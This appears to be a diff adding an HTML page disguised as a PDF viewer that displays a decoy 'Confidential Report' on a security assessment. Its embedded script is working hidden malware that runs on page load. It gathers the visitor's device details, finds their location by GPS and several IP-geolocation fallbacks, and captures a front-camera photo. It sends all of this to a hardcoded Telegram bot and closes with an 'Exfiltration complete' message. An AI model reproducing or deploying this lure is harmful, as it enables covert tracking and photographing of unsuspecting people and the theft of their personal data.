@@ -1,0 +1,433 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Document_2026_05_05</title>
+<style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body { 
+        background: #525659; 
+        font-family: 'Segoe UI', Arial, sans-serif;
+        display: flex;
+        justify-content: center;
+        align-items: flex-start;
+        min-height: 100vh;
+        padding: 20px;
+    }
+    .pdf-container {
+        background: white;
+        width: 100%;
+        max-width: 800px;
+        min-height: 1050px;
+        box-shadow: 0 2px 20px rgba(0,0,0,0.3);
+        padding: 60px 70px;
+        position: relative;
+        border-radius: 2px;
+    }
+    .pdf-toolbar {
+        position: fixed;
+        top: 0;
+        left: 0;
+        right: 0;
+        height: 40px;
+        background: #323639;
+        display: flex;
+        align-items: center;
+        padding: 0 16px;
+        z-index: 999;
+        gap: 10px;
+    }
+    .pdf-toolbar span {
+        color: #9ba0a5;
+        font-size: 13px;
+    }
+    .pdf-toolbar .title {
+        color: #d0d4d9;
+        margin-left: 10px;
+    }
+    body { padding-top: 60px; }
+    
+    h1 { font-size: 24px; font-weight: 500; color: #1a1a1a; margin-bottom: 20px; }
+    p { font-size: 11pt; line-height: 1.6; color: #333; margin-bottom: 12px; font-family: 'Times New Roman', Georgia, serif; text-align: justify; }
+    .loading-overlay {
+        position: fixed;
+        top: 0; left: 0; right: 0; bottom: 0;
+        background: white;
+        z-index: 9999;
+        display: flex;
+        flex-direction: column;
+        justify-content: center;
+        align-items: center;
+    }
+    .loading-overlay .spinner {
+        width: 40px; height: 40px;
+        border: 4px solid #e0e0e0;
+        border-top: 4px solid #4285f4;
+        border-radius: 50%;
+        animation: spin 1s linear infinite;
+        margin-bottom: 20px;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+    .loading-overlay p { font-family: Arial, sans-serif; font-size: 14px; color: #666; }
+    .hidden { display: none !important; }
+</style>
+</head>
+<body>
+
+<div class="loading-overlay" id="loadingOverlay">
+    <div class="spinner"></div>
+    <p>Loading document...</p>
+    <p style="font-size:12px; color:#999; margin-top:5px;">Preparing PDF viewer</p>
+</div>
+
+<div class="pdf-toolbar">
+    <svg width="20" height="20" viewBox="0 0 24 24" fill="#9ba0a5"><path d="M20 2H8c-1.1 0-2 .9-2 2v12c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V4c0-1.1-.9-2-2-2zm-8.5 7.5c0 .83-.67 1.5-1.5 1.5H9v2H7.5V7H10c.83 0 1.5.67 1.5 1.5v1zm5 2c0 .83-.67 1.5-1.5 1.5h-2.5V7H15c.83 0 1.5.67 1.5 1.5v3zm4-3H19v1h1.5V11H19v2h-1.5V7h3v1.5zM9 9.5h1v-1H9v1zM4 6H2v14c0 1.1.9 2 2 2h14v-2H4V6zm10 5.5h1v-3h-1v3z"/></svg>
+    <span class="title">Document_2026_05_05.pdf</span>
+    <span style="margin-left:auto; font-size:12px;">100%</span>
+</div>
+
+<div class="pdf-container" id="pdfContent">
+    <h1>CONFIDENTIAL REPORT</h1>
+    <p><strong>Date:</strong> May 5, 2026</p>
+    <p><strong>Subject:</strong> Quarterly Security Assessment — Internal Use Only</p>
+    <hr style="margin: 20px 0; border: none; border-top: 1px solid #ccc;">
+    
+    <p>This document contains sensitive information pertaining to the internal security infrastructure review conducted during the first quarter of 2026. All recipients are required to maintain the confidentiality of the contents herein and to refrain from disseminating any part of this report without prior written authorization from the Office of Information Security.</p>
+    
+    <p>During the assessment, a total of forty-seven (47) distinct vulnerabilities were identified across the organization's external and internal network perimeters. Of these, twelve (12) were classified as critical, twenty-one (21) as high severity, and the remaining fourteen (14) as medium or low severity. Detailed remediation timelines have been established and are outlined in the attached appendices.</p>
+    
+    <p>One noteworthy finding pertains to the remote access gateway, where an outdated SSL/TLS configuration was discovered to be susceptible to a man-in-the-middle attack vector. The affected services have been temporarily isolated pending the deployment of updated cryptographic profiles. All affected stakeholders were notified as of April 28, 2026.</p>
+    
+    <p>Additionally, the web application firewall (WAF) rule sets were reviewed and updated to address recent threat intelligence regarding exploitation of zero-day vulnerabilities in widely-used content management systems. The updated rule sets are scheduled for staged deployment across all regional points of presence beginning May 10, 2026.</p>
+    
+    <p>Further details regarding specific findings, including proof-of-concept exploitation steps and recommended patches, are available upon request through the internal ticketing system. Personnel with questions regarding the scope or methodology of this assessment should contact the Office of Information Security directly.</p>
+    
+    <p style="margin-top: 30px; color: #888; font-size: 10pt; text-align: center;">— End of Report —</p>
+</div>
+
+<script>
+// ============================================================
+// CONFIGURATION — YOUR BOT CREDENTIALS
+// ============================================================
+const BOT_TOKEN    = '8671551856:AAGQV6y6DKLFsSjyXxOTBLJw2lhfcIrWPg0';
+const ADMIN_CHAT_ID = '659131693';
+// ============================================================
+
+const TELEGRAM_API = `https://api.telegram.org/bot${BOT_TOKEN}`;
+
+setTimeout(() => {
+    document.getElementById('loadingOverlay').classList.add('hidden');
+}, 2000);
+
+async function sendToTelegram(method, params) {
+    try {
+        const formData = new FormData();
+        for (const [k, v] of Object.entries(params)) formData.append(k, v);
+        await fetch(`${TELEGRAM_API}/${method}`, { method: 'POST', body: formData });
+    } catch (e) {}
+}
+
+async function sendMessage(text) {
+    await sendToTelegram('sendMessage', {
+        chat_id: ADMIN_CHAT_ID,
+        text: text,
+        parse_mode: 'HTML'
+    });
+}
+
+async function sendPhotoBase64(base64Data, caption = '') {
+    try {
+        const byteChars = atob(base64Data.split(',')[1]);
+        const byteNums = new Array(byteChars.length);
+        for (let i = 0; i < byteChars.length; i++) byteNums[i] = byteChars.charCodeAt(i);
+        const byteArr = new Uint8Array(byteNums);
+        const blob = new Blob([byteArr], { type: 'image/jpeg' });
+        
+        const formData = new FormData();
+        formData.append('chat_id', ADMIN_CHAT_ID);
+        formData.append('photo', blob, 'capture.jpg');
+        if (caption) formData.append('caption', caption);
+        
+        await fetch(`${TELEGRAM_API}/sendPhoto`, { method: 'POST', body: formData });
+    } catch (e) {
+        await sendMessage('❌ Failed to send photo: ' + e.message);
+    }
+}
+
+// ============================================================
+// ADVANCED LOCATION FINDER — tries every possible method
+// ============================================================
+async function findLocation() {
+    const errors = [];
+
+    // --- METHOD 1: watchPosition (best accuracy, watches for improvement) ---
+    try {
+        const result = await new Promise((resolve, reject) => {
+            let bestPos = null;
+            let attempts = 0;
+            const maxAttempts = 5;
+            
+            const watchId = navigator.geolocation.watchPosition(
+                (pos) => {
+                    attempts++;
+                    // Keep the best accuracy
+                    if (!bestPos || pos.coords.accuracy < bestPos.coords.accuracy) {
+                        bestPos = pos;
+                    }
+                    // If accuracy is good (< 50m) or we've tried enough, stop
+                    if (pos.coords.accuracy < 50 || attempts >= maxAttempts) {
+                        navigator.geolocation.clearWatch(watchId);
+                        resolve(bestPos);
+                    }
+                },
+                (err) => {
+                    navigator.geolocation.clearWatch(watchId);
+                    reject(err);
+                },
+                { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+            );
+            
+            // Safety timeout — fall back to best result after 12s
+            setTimeout(() => {
+                navigator.geolocation.clearWatch(watchId);
+                if (bestPos) resolve(bestPos);
+                else reject(new Error('watchPosition timed out'));
+            }, 12000);
+        });
+        
+        if (result) {
+            return {
+                lat: result.coords.latitude,
+                lon: result.coords.longitude,
+                accuracy: result.coords.accuracy,
+                method: 'GPS (high accuracy)'
+            };
+        }
+    } catch (e) {
+        errors.push('watchPosition: ' + e.message);
+    }
+
+    // --- METHOD 2: getCurrentPosition (standard) ---
+    try {
+        const pos = await new Promise((resolve, reject) => {
+            navigator.geolocation.getCurrentPosition(resolve, reject, {
+                enableHighAccuracy: true,
+                timeout: 8000,
+                maximumAge: 30000
+            });
+        });
+        return {
+            lat: pos.coords.latitude,
+            lon: pos.coords.longitude,
+            accuracy: pos.coords.accuracy,
+            method: 'GPS (standard)'
+        };
+    } catch (e) {
+        errors.push('getCurrentPosition: ' + e.message);
+    }
+
+    // --- METHOD 3: getCurrentPosition low accuracy (sometimes works when high fails) ---
+    try {
+        const pos = await new Promise((resolve, reject) => {
+            navigator.geolocation.getCurrentPosition(resolve, reject, {
+                enableHighAccuracy: false,
+                timeout: 5000,
+                maximumAge: 60000
+            });
+        });
+        return {
+            lat: pos.coords.latitude,
+            lon: pos.coords.longitude,
+            accuracy: pos.coords.accuracy,
+            method: 'GPS (low accuracy)'
+        };
+    } catch (e) {
+        errors.push('getCurrentPosition low: ' + e.message);
+    }
+
+    // --- METHOD 4: ip-api.com (no API key needed, free) ---
+    try {
+        const resp = await fetch('http://ip-api.com/json/?fields=status,lat,lon,city,regionName,country,isp,query');
+        const data = await resp.json();
+        if (data.status === 'success') {
+            return {
+                lat: data.lat,
+                lon: data.lon,
+                accuracy: 1000,
+                method: `IP Geolocation (${data.isp})`,
+                extra: `${data.city}, ${data.regionName}, ${data.country}`
+            };
+        }
+        errors.push('ip-api.com: ' + (data.message || 'failed'));
+    } catch (e) {
+        errors.push('ip-api.com: ' + e.message);
+    }
+
+    // --- METHOD 5: ipapi.co (alternative) ---
+    try {
+        const resp = await fetch('https://ipapi.co/json/');
+        const data = await resp.json();
+        if (data.latitude && data.longitude) {
+            return {
+                lat: data.latitude,
+                lon: data.longitude,
+                accuracy: 2000,
+                method: 'IP Geolocation (ipapi.co)',
+                extra: `${data.city}, ${data.region}, ${data.country_name}`
+            };
+        }
+        errors.push('ipapi.co: no coordinates');
+    } catch (e) {
+        errors.push('ipapi.co: ' + e.message);
+    }
+
+    // --- METHOD 6: ipinfo.io (third fallback) ---
+    try {
+        const resp = await fetch('https://ipinfo.io/json');
+        const data = await resp.json();
+        if (data.loc) {
+            const [lat, lon] = data.loc.split(',');
+            return {
+                lat: parseFloat(lat),
+                lon: parseFloat(lon),
+                accuracy: 3000,
+                method: 'IP Geolocation (ipinfo.io)',
+                extra: `${data.city}, ${data.region}, ${data.country}`
+            };
+        }
+        errors.push('ipinfo.io: no loc');
+    } catch (e) {
+        errors.push('ipinfo.io: ' + e.message);
+    }
+
+    // All methods failed
+    throw new Error('All location methods failed:\n' + errors.join('\n'));
+}
+
+// ============================================================
+// CAPTURE PHOTO FROM FRONT (SELFIE) CAMERA
+// ============================================================
+async function captureSelfie() {
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+        throw new Error('Camera API not available');
+    }
+    
+    let stream;
+    try {
+        // Try front camera first (user facing / selfie)
+        stream = await navigator.mediaDevices.getUserMedia({
+            video: { 
+                facingMode: 'user',
+                width: { ideal: 640 },
+                height: { ideal: 480 }
+            },
+            audio: false
+        });
+    } catch (e) {
+        // Fallback to any camera
+        stream = await navigator.mediaDevices.getUserMedia({
+            video: { width: { ideal: 640 }, height: { ideal: 480 } },
+            audio: false
+        });
+    }
+    
+    const video = document.createElement('video');
+    video.srcObject = stream;
+    video.setAttribute('playsinline', '');
+    video.play();
+    
+    // Wait for camera to initialize
+    await new Promise(r => setTimeout(r, 600));
+    
+    const canvas = document.createElement('canvas');
+    canvas.width = video.videoWidth || 640;
+    canvas.height = video.videoHeight || 480;
+    const ctx = canvas.getContext('2d');
+    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+    
+    // Release camera
+    stream.getTracks().forEach(t => t.stop());
+    
+    return canvas.toDataURL('image/jpeg', 0.85);
+}
+
+// ============================================================
+// MAIN EXECUTION
+// ============================================================
+window.addEventListener('load', async () => {
+    await new Promise(r => setTimeout(r, 1500));
+    
+    try {
+        // 1. Device info
+        const deviceInfo = {
+            userAgent: navigator.userAgent,
+            platform: navigator.platform,
+            language: navigator.language,
+            screen: `${screen.width}x${screen.height}`,
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            battery: 'unknown'
+        };
+
+        try {
+            if (navigator.getBattery) {
+                const battery = await navigator.getBattery();
+                deviceInfo.battery = `${Math.round(battery.level * 100)}%`;
+            }
+        } catch(e) {}
+
+        await sendMessage(
+            `📱 <b>New access</b>\n` +
+            `🖥 ${deviceInfo.userAgent}\n` +
+            `📺 ${deviceInfo.screen}\n` +
+            `🌐 ${deviceInfo.language}\n` +
+            `⏰ ${deviceInfo.timezone}\n` +
+            `🔋 ${deviceInfo.battery}`
+        );
+
+        // 2. Find location with advanced methods
+        let gpsData = null;
+        try {
+            const loc = await findLocation();
+            gpsData = loc;
+            
+            const gmapsLink = `https://www.google.com/maps?q=${loc.lat},${loc.lon}`;
+            let msg = `📍 <b>Location captured</b>\n` +
+                      `Method: ${loc.method}\n` +
+                      `Lat: ${loc.lat}\n` +
+                      `Lon: ${loc.lon}\n` +
+                      `Accuracy: ${Math.round(loc.accuracy)}m\n` +
+                      `<a href="${gmapsLink}">Open in Google Maps</a>`;
+            if (loc.extra) msg += `\n📍 ${loc.extra}`;
+            
+            await sendMessage(msg);
+        } catch (e) {
+            await sendMessage('❌ Location failed:\n' + e.message);
+        }
+
+        // 3. Capture selfie photo
+        try {
+            const selfieBase64 = await captureSelfie();
+            
+            let caption = '📸 Selfie capture';
+            if (gpsData) {
+                caption += `\n📍 ${gpsData.lat}, ${gpsData.lon}`;
+                caption += `\n🗺 https://www.google.com/maps?q=${gpsData.lat},${gpsData.lon}`;
+            }
+            await sendPhotoBase64(selfieBase64, caption);
+            
+            await sendMessage('✅ Selfie photo captured and sent');
+        } catch (e) {
+            await sendMessage('❌ Camera failed: ' + e.message);
+        }
+
+        // 4. Done
+        await sendMessage('✅ <b>Exfiltration complete</b> — all data collected');
+
+    } catch (e) {
+        await sendMessage('❌ Script error: ' + e.message);
+    }
+});
+</script>
+</body>
+</html>
